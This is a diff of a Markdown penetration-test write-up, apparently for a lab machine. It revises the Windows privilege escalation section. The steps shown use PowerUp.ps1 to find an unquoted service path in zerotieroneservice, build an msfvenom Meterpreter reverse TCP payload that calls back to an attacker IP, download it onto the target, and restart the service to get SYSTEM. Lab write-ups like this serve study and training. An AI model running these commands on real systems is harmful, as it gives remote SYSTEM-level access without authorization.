@@ -258,46 +258,79 @@ Figure 6: Establishing an RDP session as `bitbucket` and retrieving `user.txt` f
 
 ## 👑 3. Privilege Escalation
 
-### 3.1 Enumeration with PowerUp
-`PowerUp.ps1` was transferred to the target machine to enumerate local privilege escalation vectors:
+### Hosting and Transferring PowerUp.ps1 for Privilege Escalation Enumeration
 
-First Time terminal
+To identify potential Windows privilege escalation vectors, the `PowerUp.ps1` script from PowerSploit was located on the attacker machine and hosted via a local Python HTTP server on port `8000`. The target machine (`10.48.173.96`) then successfully fetched the script via an HTTP `GET` request.
+
+#### Commands Executed
+First Time Terminal
 ```bash
 locate PowerUp.ps1
 cd /usr/share/windows-resources/powersploit/Privesc
 ls
 python3 -m http.server 8000
 ```
-2nd Time Terminal
+
+#### 📸 Proof of Concept (PoC):
+
+![Hosting PowerUp.ps1 via Python HTTP Server](./PoC/Screenshot_21.png)
+*Figure X: Locating `PowerUp.ps1` and serving it over HTTP port 8000, showing successful `GET /PowerUp.ps1` requests from the target (`10.48.173.96`).*
+
+### Generating and Hosting the Malicious Executable (`shell.exe`)
+
+To exploit the identified privilege escalation vector, a Windows reverse TCP Meterpreter executable (`shell.exe`) was generated using `msfvenom`, pointing back to the attacker machine (`192.168.132.225`) on port `4444`. A local Python HTTP server was then started on port `8002` to host and transfer the payload to the target system.
+
+#### Commands Executed
+
+2nd Time terminal
 ```bash
 msfvenom -p windows/meterpreter/reverse_tcp lhost=192.168.132.225 lport=4444 -f exe -o shell.exe
-```
-```bash
-python3 -m http.server 8001
+python3 -m http.server 8002
 ```
 
-First Time Powershell
+#### 📸 Proof of Concept (PoC):
+![Generating shell.exe with msfvenom and hosting via HTTP](./PoC/Screenshot_32.png)
+*Figure X: Generating the `shell.exe` Meterpreter payload using `msfvenom` and serving it via a Python HTTP server on port 8002.*
+
+
+
+### Enumerating Unquoted Service Paths with PowerUp.ps1
+
+After transferring `PowerUp.ps1` to the target (`C:\Users\bitbucket`), the module was imported and `Get-UnquotedService` was executed. This revealed a vulnerable unquoted service path for `zerotieroneservice` running as `LocalSystem` (`C:\Program Files (x86)\Zero Tier\Zero Tier One\ZeroTier One.exe`), where `BUILTIN\Users` have write permissions to `C:\Program Files (x86)\Zero Tier` and the service can be restarted (`CanRestart: True`).
+
+#### Commands Executed
+
+First Time powershell
 ```bash
 whoami
-wget "192.168.132.225:8000/PowerUp.ps1" -o PowerUp.ps1
+wget '192.168.132.225:8000/PowerUp.ps1' -o PowerUp.ps1
 Import-Module .\PowerUp.ps1
 Get-UnquotedService
-cd "C:\Program Files (x86)\Zero Tier
-ls
 ```
+
+#### Proof of Concept (PoC)
+![Enumerating Unquoted Service Path with PowerUp.ps1](./PoC/Screenshot_26.png)
+*Figure X: Running `Get-UnquotedService` from `PowerUp.ps1` to identify the writable unquoted service path in `zerotieroneservice`.*
+
+---
+
+### Exploiting the Unquoted Service Path (`Zero.exe`)
+
+Navigating into the writable directory `C:\Program Files (x86)\Zero Tier`, the malicious payload (`shell.exe`) was downloaded from the attacker's HTTP server and saved as `Zero.exe` so Windows would execute it first due to the unquoted space in `Zero Tier One`. Restarting `zerotieroneservice` triggered the payload as `NT AUTHORITY\SYSTEM` (causing `Start-Service` to display a standard timeout/startup error because `Zero.exe` is a reverse shell binary rather than a standard Windows service executable).
+
+#### Commands Executed
+
 2nd Time Powershell
 ```bash
-wget "192.168.132.225:8001/shell.exe" -o Zero.exe
+cd "C:\Program Files (x86)\Zero Tier"
+wget "192.168.132.225:8002/shell.exe" -o Zero.exe
 Stop-Service -name zerotieroneservice
 Start-Service -name zerotieroneservice
 ```
 
-
-#### Proof of Concept — Local Vulnerability Enumeration
-![Figure 7: PowerUp Enumeration Results](./PoC/07_powerup_enum.png)
-*Figure 7: `Invoke-AllChecks` identifying an exploitable Unquoted Service Path in `ZeroTierOneService`.*
-
----
+#### 📸 Proof of Concept (PoC):
+![Downloading Zero.exe and restarting zerotieroneservice](./PoC/Screenshot_30.png)
+*Figure Y: Downloading the reverse shell payload as `Zero.exe` into `C:\Program Files (x86)\Zero Tier` and restarting `zerotieroneservice` to trigger `SYSTEM` execution.*
 
 
 
